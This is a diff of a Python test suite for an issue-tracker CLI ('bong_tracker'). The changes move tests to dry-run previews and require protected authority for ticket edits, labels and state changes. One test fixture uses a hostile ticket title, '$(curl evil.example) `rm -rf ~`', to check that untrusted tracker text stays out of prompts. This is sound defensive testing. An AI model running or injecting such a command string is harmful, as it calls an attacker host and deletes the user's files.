+        self.assertEqual(out["max_workers"], 1)
+        self.assertEqual(out["wave"], [])
+        self.assertEqual([t["number"] for t in out["not_ready"]], [50, 51, 52])
 
 
 class TestGitlabBlockerLinks(CliTestCase):
@@ -3707,27 +3498,19 @@ class TestGitlabBlockerLinks(CliTestCase):
         with tempfile.TemporaryDirectory() as tmp:
             plan = Path(tmp) / "plan.md"
             plan.write_text(LINKED_PLAN, encoding="utf-8")
-            return self.cli(repo, fake, ["publish-plan", str(plan)])
+            return self.cli(repo, fake, ["publish-plan", str(plan), "--dry-run"])
 
-    def test_refused_blocker_link_is_a_warning_and_the_publish_still_succeeds(self) -> None:
+    def test_preview_does_not_call_the_gitlab_blocker_api(self) -> None:
         fake = CliFake(api_fails=True)
         result = self._publish_linked_plan(self.repo_for("gitlab"), fake)
         self.assertEqual(result.exit_code, 0, result.stderr)
         out = json.loads(result.stdout)
-        self.assertEqual(
-            out["tickets"][1],
-            {
-                "id": "T2",
-                "issue_number": 102,
-                "blocked_by": [101],
-                "blocker_links": "failed: #101: exit 1: 403 Forbidden",
-                "status": "created",
-            },
-        )
-        self.assertEqual(out["warnings"], ["ticket T2 (#102): blocker link failed: #101: exit 1: 403 Forbidden"])
-        self.assertEqual(len(_tracker_calls(fake, ["issue", "create"])), 2)
+        self.assertEqual(out["tickets"][1]["blocked_by"], ["<T1>"])
+        self.assertEqual(out["tickets"][1]["status"], "dry-run")
+        self.assertEqual(_tracker_calls(fake, ["issue", "create"]), [])
+        self.assertEqual(_tracker_calls(fake, ["api"]), [])
 
-    def test_blocker_link_is_skipped_with_a_warning_when_remote_repo_is_not_set(self) -> None:
+    def test_preview_without_remote_repo_does_not_call_the_blocker_api(self) -> None:
         repo = self.repo_for("gitlab")
         config = tracker_config("gitlab")
         config["remote"]["url"] = PLATFORM_URLS["gitlab"]
@@ -3737,13 +3520,13 @@ class TestGitlabBlockerLinks(CliTestCase):
         result = self._publish_linked_plan(repo, fake)
         self.assertEqual(result.exit_code, 0, result.stderr)
         out = json.loads(result.stdout)
-        self.assertEqual(out["tickets"][1]["blocker_links"], "skipped: remote.repo is not set")
-        self.assertEqual(out["warnings"], ["ticket T2 (#102): blocker link skipped: remote.repo is not set"])
+        self.assertEqual(out["tickets"][1]["blocked_by"], ["<T1>"])
+        self.assertEqual(out["tickets"][1]["status"], "dry-run")
         self.assertEqual(_tracker_calls(fake, ["api"]), [])
 
 
 class TestDryRunPlaceholders(CliTestCase):
-    def test_unmarked_plan_dry_run_shows_the_parent_command_first_and_placeholders(self) -> None:
+    def test_unmarked_plan_dry_run_shows_the_parent_command_and_placeholders(self) -> None:
         plan_text = plan_with(ticket_block("T1"), ticket_block("T2", blocked_by="T1"))
         repo = self.repo_for("github")
         with tempfile.TemporaryDirectory() as tmp:
@@ -3754,7 +3537,7 @@ class TestDryRunPlaceholders(CliTestCase):
             self.assertEqual(plan.read_text(encoding="utf-8"), plan_text)
         self.assertEqual(result.exit_code, 0, result.stderr)
         out = json.loads(result.stdout)
-        self.assertEqual(list(out)[0], "parent_cmd")
+        self.assertIn("parent_cmd", out)
         self.assertEqual(
             out["parent_cmd"],
             ["gh", "issue", "create", "--title", "Lint Plan", "--body-file", "-", "-R", "Bongbetic/demo", "--label", "spec"],
@@ -3816,16 +3599,16 @@ class TestHardenedLintAndExtractors(unittest.TestCase):
         issue = {
             "body": (
                 "```markdown\nParent: #99\nBlocked by: #88\nTouches: fake/**\n```\n"
-                "- Parent: #12\n- Blocked by: #3, #4\n- Touches: src/a.py, tests/test_a.py\n"
+                "- Parent: #12\n- Blocked by: #3, #4\n- Touches: literal:src/a.py, literal:tests/test_a.py\n"
             )
         }
         self.assertEqual(bong_tracker._extract_parent_from_issue(issue), 12)
         self.assertEqual(bong_tracker._extract_blockers_from_issue(issue), [3, 4])
-        self.assertEqual(bong_tracker._extract_touches_from_issue(issue), ["src/a.py", "tests/test_a.py"])
+        self.assertEqual(bong_tracker._extract_touches_from_issue(issue), ["literal:src/a.py", "literal:tests/test_a.py"])
 
     def test_lint_plan_rejects_multiple_or_missing_state_labels_and_invalid_touches(self) -> None:
         multi = plan_with(ticket_block("T1", labels="ticket, ready-for-agent, needs-human"))
-        self.assertEqual(_codes(bong_tracker.lint_plan(multi)["errors"]), ["multiple-state-labels"])
+        self.assertEqual(_codes(bong_tracker.lint_plan(multi)["errors"]), ["invalid-contract", "multiple-state-labels"])
 
         missing_state = plan_with(ticket_block("T1", labels="ticket"))
         self.assertEqual(_codes(bong_tracker.lint_plan(missing_state)["errors"]), ["missing-state-label"])
@@ -3836,7 +3619,7 @@ class TestHardenedLintAndExtractors(unittest.TestCase):
         for bad_touch in ("/", "./"):
             with self.subTest(touches=bad_touch):
                 bad = plan_with(ticket_block("T1", touches=bad_touch))
-                self.assertEqual(_codes(bong_tracker.lint_plan(bad)["errors"]), ["invalid-touches"])
+                self.assertEqual(_codes(bong_tracker.lint_plan(bad)["errors"]), ["invalid-contract", "invalid-touches"])
 
     def test_lint_plan_ignores_fenced_acceptance_checkboxes(self) -> None:
         text = plan_with(ticket_block("T1", acceptance="```markdown\n- [ ] inside fence\n```"))
@@ -3891,22 +3674,20 @@ DEPTH_PLAN = (
 class TestReviewLensLabels(CliTestCase):
     """publish-plan records the lenses approved with the plan as review-<lens> labels on the tracker."""
 
-    def test_publish_labels_only_the_deep_ticket_with_its_approved_lenses(self) -> None:
+    def test_preview_labels_only_the_deep_ticket_with_its_declared_lenses(self) -> None:
         repo = self.repo_for("github")
         with tempfile.TemporaryDirectory() as tmp:
             plan = Path(tmp) / "plan.md"
             plan.write_text(DEPTH_PLAN, encoding="utf-8")
             fake = CliFake(issues=[{"number": 1, "title": "Depth Plan", "body": "Legacy spec"}])
-            result = self.cli(repo, fake, ["publish-plan", str(plan)])
+            result = self.cli(repo, fake, ["publish-plan", str(plan), "--dry-run"])
         self.assertEqual(result.exit_code, 0, result.stderr)
-        standard, deep = _tracker_calls(fake, ["issue", "create"])
+        standard, deep = [row["cmd"] for row in json.loads(result.stdout)["tickets"]]
         # A standard ticket's command is the one it was before lens labels existed.
         self.assertEqual(standard, CREATE_COMMANDS["github"][0])
         labels = [deep[i + 1] for i, word in enumerate(deep) if word == "--label"]
         self.assertEqual(labels, ["ticket", "ready-for-agent", "review-security", "review-data"])
-        tickets = json.loads(result.stdout)["tickets"]
-        self.assertNotIn("review_labels", tickets[0])
-        self.assertEqual(tickets[1]["review_labels"], ["review-security", "review-data"])
+        self.assertEqual(_tracker_calls(fake, ["issue", "create"]), [])
 
     def test_dry_run_shows_the_lens_labels(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
@@ -3917,7 +3698,7 @@ class TestReviewLensLabels(CliTestCase):
         self.assertEqual(cmd[cmd.index("--label") + 1], "ticket,ready-for-agent,review-security,review-data")
 
     def test_config_floor_lenses_are_recorded_too(self) -> None:
-        ticket = bong_tracker.parse_plan_markdown(plan_with(ticket_block("T1", touches="src/db/m.sql")))["tickets"][0]
+        ticket = bong_tracker.parse_plan_markdown(plan_with(ticket_block("T1", touches="literal:src/db/m.sql")))["tickets"][0]
         config = {"review": {"deep_paths": [{"paths": ["src/db/**"], "lenses": ["data"]}]}}
         self.assertEqual(bong_tracker.approved_lens_labels(ticket, config), ["review-data"])
         self.assertEqual(bong_tracker.approved_lens_labels(ticket, {}), [])
@@ -3940,15 +3721,12 @@ class TestReviewLensLabels(CliTestCase):
         self.assertIn("does not remove review-data", error)
         self.assertIn("review-depth-5", error)
         self.assertEqual(_writes(fake.calls), [])
-        # Adding a lens raises the depth; removing any other label is unchanged.
+        # Adding a lens and removing another label still needs a protected grant.
         fake = CliFake()
         result = self.cli(repo, fake, ["ticket-label", "5", "--add", "review-api", "--remove", "review-needed"])
-        self.assertEqual(result.exit_code, 0, result.stderr)
-        self.assertEqual(
-            _writes(fake.calls),
-            [["gh", "issue", "edit", "5", "--add-label", "review-api", "--remove-label", "review-needed",
-              "-R", "Bongbetic/demo"]],
-        )
+        self.assertEqual(result.exit_code, 1, result.stderr)
+        self.assertIn("protected authority", json.loads(result.stderr)["error"])
+        self.assertEqual(_writes(fake.calls), [])
 
 
 class TestTicketEditAndFinishDrift(CliTestCase):
@@ -3969,15 +3747,19 @@ class TestTicketEditAndFinishDrift(CliTestCase):
                         fake,
                         ["ticket-edit", "5", "--title", "New title", "--body-file", str(body_file)],
                     )
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                self.assertEqual(json.loads(result.stdout), {"ticket": 5, "edited": True})
-                self.assertEqual(_writes(fake.calls), [expected_cmds[platform]])
+                self.assertEqual(result.exit_code, 1, result.stderr)
+                self.assertIn("protected authority", json.loads(result.stderr)["error"])
+                self.assertEqual(_writes(fake.calls), [])
+                cmd, _ = bong_tracker.build_issue_edit_cmd(
+                    platform, PLATFORM_CLIS[platform], "Bongbetic/demo", "5", "New title", "New body"
+                )
+                self.assertEqual(cmd, expected_cmds[platform])
 
     def test_ticket_edit_validation_errors(self) -> None:
         repo = self.repo_for("github")
         for argv, needle in (
-            (["ticket-edit", "5"], "Provide --title, --body, or --body-file"),
-            (["ticket-edit", "5", "--title", "   "], "--title must not be empty"),
+            (["ticket-edit", "5"], "protected authority"),
+            (["ticket-edit", "5", "--title", "   "], "protected authority"),
             (["ticket-edit", "../bad", "--title", "ok"], "invalid id"),
         ):
             with self.subTest(argv=argv):
@@ -3985,6 +3767,13 @@ class TestTicketEditAndFinishDrift(CliTestCase):
                 self.assertEqual(res.exit_code, 1)
                 self.assertEqual(res.stdout, "")
                 self.assertIn(needle, json.loads(res.stderr)["error"])
+        for title, body, revision, needle in (
+            (None, None, "rev-1", "provide a title or body"),
+            ("   ", None, "rev-1", "title must not be empty"),
+            ("Title", None, "", "current issue revision required"),
+        ):
+            with self.subTest(title=title, revision=revision), self.assertRaisesRegex(ValueError, needle):
+                bong_tracker.issue_edit_request("5", title, body, revision)
 
     def test_finish_spec_warns_when_origin_base_is_ahead(self) -> None:
         repo = self.repo_for("github")
@@ -4010,13 +3799,13 @@ class TestTicketEditAndFinishDrift(CliTestCase):
         self.assertEqual(dry["status"], "dry-run")
         self.assertEqual(len(dry["warnings"]), 1)
         self.assertIn("1 commit(s) behind origin/main", dry["warnings"][0])
-        self.assertEqual(out["status"], "ok")
-        self.assertEqual(len(out["warnings"]), 1)
-        self.assertIn("1 commit(s) behind origin/main", out["warnings"][0])
+        self.assertEqual(out["status"], "refused")
+        self.assertIn("protected exact-build acceptance", out["reason"])
+        self.assertEqual(_writes(fake.calls), [])
 
 
 class TestUserApprovedTransitions(CliTestCase):
-    """A no-evidence close and the ready-for-agent state need the user's decision for the ticket as it reads now."""
+    """Legacy decisions are inspected but cannot replace protected effect grants."""
 
     CHILD = make_issue(7, ["ticket", "needs-human"], "src/a.py", parent=1)
     # A triage issue outside any spec: no Parent line and no parent field.
@@ -4049,11 +3838,10 @@ class TestUserApprovedTransitions(CliTestCase):
 
     def _cases(self) -> list[tuple[str, list[str], tuple[str, str]]]:
         return [
-            ("close", self.CLOSE_ARGV, bong_tracker.CLOSE_DECISION),
             ("ready", self.READY_ARGV, bong_tracker.READY_DECISION),
         ]
 
-    def test_refused_without_a_decision_then_allowed_once_the_named_decision_is_approved(self) -> None:
+    def test_ready_decision_does_not_authorize_an_unprotected_label_edit(self) -> None:
         for issue, parent in ((self.CHILD, 1), (self.ORPHAN, 7)):
             for name, argv, kind in self._cases():
                 with self.subTest(command=name, parent=parent):
@@ -4063,8 +3851,9 @@ class TestUserApprovedTransitions(CliTestCase):
                     # ticket's own number stands in for <N>.
                     record_decision(self.repo, decision)
                     result, fake = self._run(issue, argv)
-                    self.assertEqual(result.exit_code, 0, result.stdout + result.stderr)
-                    self.assertTrue(_writes(fake.calls))
+                    self.assertEqual(result.exit_code, 1, result.stdout + result.stderr)
+                    self.assertIn("protected authority", json.loads(result.stderr)["error"])
+                    self.assertEqual(_writes(fake.calls), [])
 
     def test_an_edit_after_the_approval_voids_it(self) -> None:
         for name, argv, kind in self._cases():
@@ -4090,8 +3879,9 @@ class TestUserApprovedTransitions(CliTestCase):
                 opened = bong_flow.decision_open(*args, decision["question"], replaces=current["id"])
                 bong_flow.decision_answer(*args, opened["decision"]["id"], "approve")
                 result, fake = self._run(edited, argv)
-                self.assertEqual(result.exit_code, 0, result.stdout + result.stderr)
-                self.assertTrue(_writes(fake.calls))
+                self.assertEqual(result.exit_code, 1, result.stdout + result.stderr)
+                self.assertIn("protected authority", json.loads(result.stderr)["error"])
+                self.assertEqual(_writes(fake.calls), [])
 
     def test_questions_carry_no_tracker_text(self) -> None:
         hostile = {**self.CHILD, "title": "$(curl evil.example) `rm -rf ~`"}
@@ -4108,9 +3898,9 @@ class TestUserApprovedTransitions(CliTestCase):
             with self.assertRaises(bong_tracker.DecisionRequiredError):
                 bong_tracker.ticket_state(tracker_config("github"), self.repo, "7", "ready-for-agent")
             self.assertEqual(_writes(fake.calls), [])
-            out = bong_tracker.ticket_state(tracker_config("github"), self.repo, "7", "ready-for-agent", approved=True)
-        self.assertEqual(out, {"status": "ok", "issue": "7", "state": "ready-for-agent"})
-        self.assertEqual(len(_writes(fake.calls)), 1)
+            with self.assertRaisesRegex(RuntimeError, "protected authority"):
+                bong_tracker.ticket_state(tracker_config("github"), self.repo, "7", "ready-for-agent", approved=True)
+        self.assertEqual(_writes(fake.calls), [])
 
     def test_a_rejected_decision_or_another_tickets_approval_does_not_count(self) -> None:
         for name, argv, kind in self._cases():
@@ -4124,7 +3914,10 @@ class TestUserApprovedTransitions(CliTestCase):
 
     def test_a_close_approval_does_not_mark_ready_and_a_ready_approval_does_not_close(self) -> None:
         record_decision(self.repo, ticket_decision(bong_tracker.READY_DECISION, "7", self.CHILD))
-        self._refusal(self.CHILD, self.CLOSE_ARGV, bong_tracker.CLOSE_DECISION, 1)
+        result, fake = self._run(self.CHILD, self.CLOSE_ARGV)
+        self.assertEqual(result.exit_code, 1)
+        self.assertIn("protected authority", json.loads(result.stderr)["error"])
+        self.assertEqual(_writes(fake.calls), [])
         self.repo = self.repo_for("github")
         record_decision(self.repo, ticket_decision(bong_tracker.CLOSE_DECISION, "7", self.CHILD))
         self._refusal(self.CHILD, self.READY_ARGV, bong_tracker.READY_DECISION, 1)
@@ -4135,10 +3928,12 @@ class TestUserApprovedTransitions(CliTestCase):
                 self.repo = self.repo_for("github")
                 record_decision(self.repo, ticket_decision(kind, "7", self.CHILD), state=".bong/other-state.json")
                 self._refusal(self.CHILD, argv, kind, 1)
-                result, _ = self._run(self.CHILD, ["--state", ".bong/other-state.json", *argv])
-                self.assertEqual(result.exit_code, 0, result.stdout + result.stderr)
+                result, fake = self._run(self.CHILD, ["--state", ".bong/other-state.json", *argv])
+                self.assertEqual(result.exit_code, 1, result.stdout + result.stderr)
+                self.assertIn("protected authority", json.loads(result.stderr)["error"])
+                self.assertEqual(_writes(fake.calls), [])
 
-    def test_prototype_close_without_evidence_needs_manual_decision(self) -> None:
+    def test_prototype_close_without_evidence_needs_protected_acceptance(self) -> None:
         design = self.repo / "docs" / "design.md"
         design.parent.mkdir(parents=True)
         design.write_text("# Design\n\nStatus: active\n", encoding="utf-8")
@@ -4147,11 +3942,8 @@ class TestUserApprovedTransitions(CliTestCase):
         prototype = make_issue(7, ["ticket", "prototype", "needs-human"], "docs/design.md", parent=1)
         result, fake = self._run(prototype, ["ticket-close", "7", "--verified", "--no-evidence", "approved"])
         self.assertEqual(result.exit_code, 1, result.stdout + result.stderr)
-        decision = json.loads(result.stdout)["decision"]
-        record_decision(self.repo, decision)
-        result, fake = self._run(prototype, ["ticket-close", "7", "--verified", "--no-evidence", "approved"])
-        self.assertEqual(result.exit_code, 0, result.stdout + result.stderr)
-        self.assertIn("prototype_design", json.loads(result.stdout))
+        self.assertIn("protected authority", json.loads(result.stderr)["error"])
+        self.assertEqual(_writes(fake.calls), [])
 
     def test_in_progress_and_in_review_need_a_ticket_already_cleared_for_a_worker(self) -> None:
         for labels in ([], ["ticket", "needs-triage"], ["ticket", "needs-grilling"], ["ticket", "blocked"]):
@@ -4165,17 +3957,19 @@ class TestUserApprovedTransitions(CliTestCase):
             with self.subTest(current=current):
                 issue = {**self.CHILD, "labels": ["ticket", current]}
                 result, fake = self._run(issue, ["ticket-state", "7", "in-progress"])
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                self.assertEqual(len(_writes(fake.calls)), 1)
+                self.assertEqual(result.exit_code, 1, result.stderr)
+                self.assertIn("protected authority", json.loads(result.stderr)["error"])
+                self.assertEqual(_writes(fake.calls), [])
 
-    def test_other_states_need_no_decision(self) -> None:
+    def test_other_states_still_need_protected_authority(self) -> None:
         for state in ("needs-human", "needs-grilling", "blocked"):
             with self.subTest(state=state):
                 result, fake = self._run(self.ORPHAN, ["ticket-state", "7", state])
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                self.assertEqual(json.loads(result.stdout), {"status": "ok", "issue": "7", "state": state})
+                self.assertEqual(result.exit_code, 1, result.stderr)
+                self.assertIn("protected authority", json.loads(result.stderr)["error"])
+                self.assertEqual(_writes(fake.calls), [])
 
-    def test_ticket_label_refuses_to_add_a_state_label_but_still_removes_one(self) -> None:
+    def test_ticket_label_refuses_state_addition_and_unprotected_removal(self) -> None:
         for label in bong_tracker.TICKET_STATE_LABELS:
             with self.subTest(label=label):
                 result, fake = self._run(self.CHILD, ["ticket-label", "7", "--add", "prototype", label])
@@ -4185,46 +3979,35 @@ class TestUserApprovedTransitions(CliTestCase):
                 self.assertIn("ticket-state 7 <state>", error)
                 self.assertEqual(_writes(fake.calls), [])
         result, fake = self._run(self.CHILD, ["ticket-label", "7", "--remove", "in-review"])
-        self.assertEqual(result.exit_code, 0, result.stderr)
+        self.assertEqual(result.exit_code, 1, result.stderr)
+        self.assertIn("protected authority", json.loads(result.stderr)["error"])
+        self.assertEqual(_writes(fake.calls), [])
 
-    def test_publish_plan_sets_ready_for_agent_from_the_approved_plan_without_a_decision(self) -> None:
+    def test_publish_preview_shows_ready_labels_without_creating_issues(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             plan = Path(tmp) / "plan.md"
             plan.write_text(LINKED_PLAN, encoding="utf-8")
             fake = CliFake(issues=[{"number": 1, "title": "Linked Plan", "body": "Legacy spec"}])
             with mock.patch.object(bong_tracker, "require_ticket_decision", side_effect=AssertionError("asked")):
-                result = self.cli(self.repo, fake, ["publish-plan", str(plan)])
+                result = self.cli(self.repo, fake, ["publish-plan", str(plan), "--dry-run"])
         self.assertEqual(result.exit_code, 0, result.stderr)
-        creates = _tracker_calls(fake, ["issue", "create"])
-        self.assertTrue(creates)
-        self.assertTrue(all("ready-for-agent" in cmd for cmd in creates))
+        previews = [row["cmd"] for row in json.loads(result.stdout)["tickets"]]
+        self.assertTrue(all("ready-for-agent" in cmd for cmd in previews))
+        self.assertEqual(_tracker_calls(fake, ["issue", "create"]), [])
         self.assertFalse((self.repo / ".bong" / "state.json").exists())
 
 
 class TestPublicationRecoveryAndPlanRequirements(unittest.TestCase):
-    def test_interrupted_publication_is_visible_to_another_clone(self) -> None:
-        class Remote(FakeTracker):
-            def __call__(self, cmd, cwd=None, input_text=None, check=True):
-                if cmd[1:3] == ["issue", "create"]:
-                    self.created += 1
-                    num = 100 + self.created
-                    if self.created == 3:
-                        raise RuntimeError("interrupted")
-                    self.issues.append({"number": num, "title": _flag(cmd, "--title"), "body": input_text or "", "state": "closed"})
-                    return _done(cmd, json.dumps({"number": num}))
-                return super().__call__(cmd, cwd=cwd, input_text=input_text, check=check)
-        with tempfile.TemporaryDirectory() as tmp:
-            plan = Path(tmp) / "plan.md"
-            plan.write_text(plan_with(ticket_block("T1") + ticket_block("T2")), encoding="utf-8")
-            remote = Remote()
-            with mock.patch.object(bong_tracker, "run_cmd", new=remote):
-                with self.assertRaisesRegex(RuntimeError, "interrupted"):
-                    bong_tracker.publish_plan(plan, tracker_config("gitea"), Path(tmp))
-            parent = remote.issues[0]
-            self.assertIn('<!-- bong-expected-tickets: ["T1","T2"] -->', parent["body"])
-            result = bong_tracker.compute_ready_wave(remote.issues, 101)
-            self.assertFalse(result["all_children_closed"])
-            self.assertTrue(result["publication_problem"])
+    def test_incomplete_publication_manifest_holds_readiness(self) -> None:
+        key = "a" * 32
+        parent = {"number": 101, "title": "Spec", "state": "open", "labels": ["spec"],
+                  "body": f'<!-- bong-publication: {key}:parent -->\n<!-- bong-expected-tickets: ["T1","T2"] -->'}
+        child = make_issue(102, READY, "src/a.py", parent=101)
+        child["body"] += f"\n<!-- bong-publication: {key}:T1 -->"
+        result = verified_wave([parent, child], 101)
+        self.assertFalse(result["all_children_closed"])
+        self.assertTrue(result["publication_problem"])
+        self.assertEqual(result["wave"], [])
 
     def test_end_to_end_verification_rejects_template_placeholders(self) -> None:
         for command in ("<one exact command>", "...", "pytest ...", "pytest <tests>"):
@@ -4234,73 +4017,53 @@ class TestPublicationRecoveryAndPlanRequirements(unittest.TestCase):
         text = plan_with(ticket_block()).replace("## End-to-End Verification\npytest", "## End-to-End Verification\npytest -q tests/integration")
         self.assertEqual(bong_tracker.lint_plan(text)["status"], "ok")
 
-    def test_fenced_publication_metadata_is_ignored_and_preserved(self) -> None:
+    def test_fenced_publication_metadata_is_ignored_and_preserved_in_preview(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             plan = root / "plan.md"
             example = ("```markdown\n<!-- bong-publication-id: " + "a" * 32 + " -->\n"
                        "<!-- bong-pending: parent -->\n<!-- bong-pending: T1 -->\n```\n")
-            plan.write_text(plan_with(ticket_block()) + example, encoding="utf-8")
+            text = plan_with(ticket_block()) + example
+            plan.write_text(text, encoding="utf-8")
             fake = FakeTracker()
             with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-                result = bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-            self.assertEqual(result["parent_issue"], 101)
-            text = plan.read_text(encoding="utf-8")
-            self.assertIn(example, text)
-            visible = "\n".join(bong_tracker._masked_lines(text.splitlines()))
-            self.assertNotIn("<!-- bong-publication-id: " + "a" * 32 + " -->", visible)
-            self.assertRegex(visible, r"<!-- bong-publication-id: [0-9a-f]{32} -->")
+                result = bong_tracker.publish_plan(plan, tracker_config("gitea"), root, dry_run=True)
+            self.assertEqual(result["parent_issue"], "<parent>")
+            self.assertEqual(plan.read_text(encoding="utf-8"), text)
+            self.assertNotIn("<!-- bong-publication-id: " + "a" * 32 + " -->", "\n".join(bong_tracker._masked_lines(text.splitlines())))
+            self.assertEqual(_create_count(fake), 0)
 
     def test_parent_identity_does_not_change_end_to_end_command(self) -> None:
-        with tempfile.TemporaryDirectory() as tmp:
-            root = Path(tmp)
-            plan = root / "plan.md"
-            plan.write_text("# Spec\n\n## End-to-End Verification\npytest\n\n" + ticket_block(), encoding="utf-8")
-            bodies = []
-            fake = FakeTracker()
-            def record(cmd, cwd=None, input_text=None, check=True):
-                if cmd[1:3] == ["issue", "create"]:
-                    bodies.append(input_text)
-                return fake(cmd, cwd=cwd, input_text=input_text, check=check)
-            with mock.patch.object(bong_tracker, "run_cmd", new=record):
-                bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-            self.assertEqual(bong_tracker.plan_e2e_command(bodies[0]), "pytest")
+        spec = "# Spec\n\n## End-to-End Verification\npytest\n\n"
+        self.assertEqual(bong_tracker.plan_e2e_command(spec), "pytest")
+        marked = spec.replace("# Spec", "# Spec\n<!-- bong-parent: #101 -->")
+        self.assertEqual(bong_tracker.plan_e2e_command(marked), "pytest")
 
-    def test_lost_child_create_with_invisible_result_never_creates_again(self) -> None:
+    def test_unmanaged_child_publication_cannot_attempt_a_create(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             plan = root / "plan.md"
-            plan.write_text(plan_with(ticket_block()), encoding="utf-8")
+            plan.write_text(LINKED_PLAN, encoding="utf-8")
             fake = FakeTracker()
-            def lost_child(cmd, cwd=None, input_text=None, check=True):
-                if cmd[1:3] == ["issue", "create"] and fake.created == 1:
-                    fake.created += 1
-                    raise RuntimeError("response lost")
-                return fake(cmd, cwd=cwd, input_text=input_text, check=check)
-            with mock.patch.object(bong_tracker, "run_cmd", new=lost_child):
-                with self.assertRaisesRegex(RuntimeError, "response lost"):
-                    bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-                with self.assertRaisesRegex(RuntimeError, "not visible"):
-                    bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-            self.assertEqual(fake.created, 2)
+            with mock.patch.object(bong_tracker, "run_cmd", new=fake):
+                for _ in range(2):
+                    with self.assertRaisesRegex(RuntimeError, "trusted authority"):
+                        bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
+            self.assertEqual(_create_count(fake), 0)
 
-    def test_lost_create_response_with_invisible_result_never_creates_again(self) -> None:
+    def test_unmanaged_parent_publication_cannot_attempt_a_create(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             plan = root / "plan.md"
-            plan.write_text(plan_with(ticket_block()), encoding="utf-8")
+            text = plan_with(ticket_block())
+            plan.write_text(text, encoding="utf-8")
             fake = FakeTracker()
-            def lost(cmd, cwd=None, input_text=None, check=True):
-                if cmd[1:3] == ["issue", "create"]:
-                    fake.created += 1
-                    raise RuntimeError("response lost")
-                return fake(cmd, cwd=cwd, input_text=input_text, check=check)
-            with mock.patch.object(bong_tracker, "run_cmd", new=lost):
-                with self.assertRaisesRegex(RuntimeError, "response lost"):
-                    bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-                with self.assertRaisesRegex(RuntimeError, "not visible"):
-                    bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-            self.assertEqual(fake.created, 1)
+            with mock.patch.object(bong_tracker, "run_cmd", new=fake):
+                for _ in range(2):
+                    with self.assertRaisesRegex(RuntimeError, "trusted authority"):
+                        bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
+            self.assertEqual(_create_count(fake), 0)
+            self.assertEqual(plan.read_text(encoding="utf-8"), text)
 
     def test_lint_requires_complete_sections_and_nonblank_criteria(self) -> None:
         good = plan_with(ticket_block())
@@ -4309,39 +4072,25 @@ class TestPublicationRecoveryAndPlanRequirements(unittest.TestCase):
             ("- Blocked by: none\n", "", "missing-blockers"),
             ("**Scope**\n- Implement work", "**Scope**\n", "missing-scope"),
             ("**Out of Scope**\n- Unrelated changes", "**Out of Scope**\n", "missing-out-of-scope"),
-            ("- [ ] Works", "- [ ] \n- [ ] Works", "missing-acceptance"),
+            ("- [ ] AC-1: Works", "- [ ] \n- [ ] AC-1: Works", "missing-acceptance"),
         ]
         for before, after, code in changes:
             with self.subTest(code=code):
                 self.assertIn(code, _codes(bong_tracker.lint_plan(good.replace(before, after))["errors"]))
 
-    def test_retry_recovers_parent_and_child_after_ambiguous_create(self) -> None:
-        class Remote(FakeTracker):
-            def __init__(self):
-                super().__init__()
-                self.fail = True
-            def __call__(self, cmd, cwd=None, input_text=None, check=True):
-                if cmd[1:3] == ["issue", "create"]:
-                    self.created += 1
-                    num = 100 + self.created
-                    self.issues.append({"number": num, "title": _flag(cmd, "--title"), "body": input_text or ""})
-                    if self.fail:
-                        self.fail = False
-                        raise RuntimeError("response lost")
-                    return _done(cmd, json.dumps({"number": num}))
-                return super().__call__(cmd, cwd=cwd, input_text=input_text, check=check)
+    def test_repeated_preview_does_not_create_or_mutate_the_plan(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             plan = root / "plan.md"
-            plan.write_text(plan_with(ticket_block()), encoding="utf-8")
-            fake = Remote()
+            text = plan_with(ticket_block())
+            plan.write_text(text, encoding="utf-8")
+            fake = FakeTracker()
             with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-                with self.assertRaisesRegex(RuntimeError, "response lost"):
-                    bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-                out = bong_tracker.publish_plan(plan, tracker_config("gitea"), root)
-            self.assertEqual(out["parent_issue"], 101)
-            self.assertEqual(fake.created, 2)
-            self.assertEqual(out["tickets"][0]["issue_number"], 102)
+                first = bong_tracker.publish_plan(plan, tracker_config("gitea"), root, dry_run=True)
+                second = bong_tracker.publish_plan(plan, tracker_config("gitea"), root, dry_run=True)
+            self.assertEqual(first, second)
+            self.assertEqual(_create_count(fake), 0)
+            self.assertEqual(plan.read_text(encoding="utf-8"), text)
 
 
 if __name__ == "__main__":
